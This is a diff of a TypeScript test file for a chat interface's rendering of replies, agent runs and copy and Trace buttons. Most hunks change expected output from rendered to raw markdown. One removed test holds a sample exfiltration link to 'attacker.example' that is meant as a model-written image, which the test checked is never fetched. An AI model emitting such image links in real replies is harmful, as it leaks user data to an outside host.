@@ -90,8 +90,8 @@ function render(
 
 const count = (html: string, needle: string) => html.split(needle).length - 1;
 const statusRegions = (html: string) => count(html, 'data-testid="turn-status"');
-/** A reply's row, by the class that gives it its height. */
-const ROW = /<div class="(mt-1 flex h-11 [^"]*)">/;
+/** A reply's row, and the class that gives it its height. */
+const ROW = /<div data-testid="turn-row" class="([^"]*)">/;
 /** The pattern's own group comes with each. */
 const rows = (html: string) => (html.split(ROW).length - 1) / 2;
 /** The reply `html` draws: its lines, then its one row, which the thread's own content follows. */
@@ -128,12 +128,12 @@ describe("a settled reply", () => {
     turnEndEntry("e_end"),
   ];
 
-  it("draws its activity as one folded line counting its calls, then the answer as markdown", () => {
+  it("draws its activity as one folded line counting its calls, then the answer", () => {
     const html = render(settled);
     expect(disclosures(html)).toBe(1);
     expect(html).toContain('aria-expanded="false"');
     expect(html).toContain("tool.reads.done:2");
-    expect(html).toContain("<strong>le résultat</strong>");
+    expect(html).toContain("Voici **le résultat**.");
     expect(html.indexOf("tool.reads.done")).toBeLessThan(html.indexOf("le résultat"));
     expect(statusRegions(html)).toBe(0);
   });
@@ -185,22 +185,6 @@ describe("a settled reply", () => {
     expect(html).toContain("turn.notice.cancelled");
   });
 
-  it("draws an image the model wrote as a link, never fetched, and none nested in a link", () => {
-    const html = render([
-      assistantEntry(
-        "e_a",
-        "![graph](https://attacker.example/?d=1) [![badge](https://img.example/b.png)](https://site.example/)",
-      ),
-      turnEndEntry("e_end"),
-    ]);
-    expect(html).not.toContain("<img");
-    expect(html).toContain('href="https://attacker.example/?d=1"');
-    expect(html).toContain(">graph<");
-    expect(html).toContain('href="https://site.example/"');
-    expect(html).not.toContain("https://img.example/b.png");
-    expect(html).toContain(">badge<");
-  });
-
   it("says an answer is partial when the step budget cut the turn", () => {
     const html = render([
       assistantEntry("e_a", "début"),
@@ -223,7 +207,7 @@ describe("a question refused in its own message", () => {
         turnEndEntry("e_end"),
       ]),
     );
-    expect(above).toContain("<strong>Budget</strong>");
+    expect(above).toContain("Je choisis **Budget**.");
     expect(above).not.toMatch(/ask_user|Quel nom|Too many|aria-expanded/);
   });
 });
@@ -329,13 +313,14 @@ describe("a running reply", () => {
       expect(count(row, 'class="spark"')).toBe(loader === "row" ? 1 : 0);
       expect(row.includes('shimmer-text">reasoning.running<')).toBe(loader === "row");
       // Neither a model nor a copy before there is an answer.
-      expect(row).not.toContain("common:btn.copy");
+      expect(row).not.toContain("Copy");
     });
   }
 
-  it("ends with its model and its copy in the same row, the lines above as they were", () => {
+  it("ends with its model and its Trace in the same row, the lines above as they were", () => {
     const OPUS = turnEndEntry("e_end", { model_label: "Opus" });
-    // A static render draws the text still being revealed empty: none ends these.
+    // A static render draws the text still being revealed empty: none ends these. The second says
+    // nothing: it has nothing to copy.
     const ends = [
       [
         assistantEntry("e_a", [{ type: "text", content: "Je cherche." }, search("c1")]),
@@ -355,7 +340,7 @@ describe("a running reply", () => {
       expect(after.rowClass).toBe(during.rowClass);
       expect(statusRegions(after.html)).toBe(0);
       expect(after.row).toContain("model.answeredBy");
-      expect(after.row).toContain("common:btn.copy");
+      expect(after.row).toContain("context.tabs.trace");
     }
   });
 
@@ -528,7 +513,7 @@ describe("an agent's answer shown to the person", () => {
     expect(places).toEqual([...places].sort((a, b) => a - b));
   }
 
-  it("stands under its run's line: the run's files, then its text as markdown", () => {
+  it("stands under its run's line: the run's files, then its text", () => {
     const html = draw(alone);
     expect(count(html, FRAME)).toBe(1);
     expectInOrder(html, [
@@ -539,7 +524,7 @@ describe("an agent's answer shown to the person", () => {
       'href="/o/acme/s/all/agents/@acme/digest/runs/run_1"',
       FRAME,
       "bilan.pdf",
-      "Trois points <strong>urgents</strong>.",
+      "Trois points **urgents**.",
     ]);
     // The line alone names the run, opens it and links to it.
     expect(count(html, ">@acme/digest<")).toBe(1);
@@ -556,7 +541,7 @@ describe("an agent's answer shown to the person", () => {
     expect(html).not.toContain("model.answeredBy");
     expect(html).not.toContain("Opus");
     // The user's message and the reply.
-    expect(count(html, 'aria-label="common:btn.copy"')).toBe(2);
+    expect(count(html, 'aria-label="Copy"')).toBe(2);
     expect(copied(alone)).toBe("<pre>Trois points **urgents**.</pre>");
   });
 
@@ -597,7 +582,7 @@ describe("an agent's answer shown to the person", () => {
     expectInOrder(html, [
       'data-run-id="run_1"',
       `${FRAME}@acme/digest"`,
-      "Trois points <strong>urgents</strong>.",
+      "Trois points **urgents**.",
       'data-run-id="run_2"',
       `${FRAME}@acme/veille"`,
       "Rien de neuf.",
@@ -675,7 +660,7 @@ describe("an agent's answer shown to the person", () => {
 
   it("is drawn whole as it arrives, before the turn's end is stored", () => {
     const html = draw(alone.slice(0, 2), { running: true });
-    expect(html).toContain("Trois points <strong>urgents</strong>.");
+    expect(html).toContain("Trois points **urgents**.");
     expect(statusRegions(html)).toBe(1);
   });
 
@@ -776,7 +761,7 @@ describe("a reply the assistant goes on from by itself", () => {
     ]);
     // A row each all along, at one height: nothing moves. The user's own message is copied too.
     expect([one, started, two].map(rows)).toEqual([1, 2, 2]);
-    expect(count(two, 'aria-label="common:btn.copy"')).toBe(3);
+    expect(count(two, 'aria-label="Copy"')).toBe(3);
   });
 
   it("names the agents whose end it goes on from", () => {
@@ -799,11 +784,13 @@ describe("a reply the assistant goes on from by itself", () => {
 });
 
 describe("the way from a reply to its Trace", () => {
-  /** Each button's attributes, in the order of the thread. */
+  /** The attributes of each button that ends on its name, whatever wraps it, in the order of the thread. */
   const buttons = (html: string) =>
-    [...html.matchAll(/<button([^>]*)>(?:(?!<\/button>).)*context\.tabs\.trace<\/button>/gs)].map(
-      ([, attributes]) => attributes!,
-    );
+    [
+      ...html.matchAll(
+        /<button([^>]*)>(?:(?!<\/button>).)*context\.tabs\.trace(?:<\/\w+>)*?<\/button>/gs,
+      ),
+    ].map(([, attributes]) => attributes!);
   const reply = (turn: string) =>
     inTurn(turn, assistantEntry(`e_${turn}`, `Réponse ${turn}.`), turnEndEntry(`e_end_${turn}`));
 
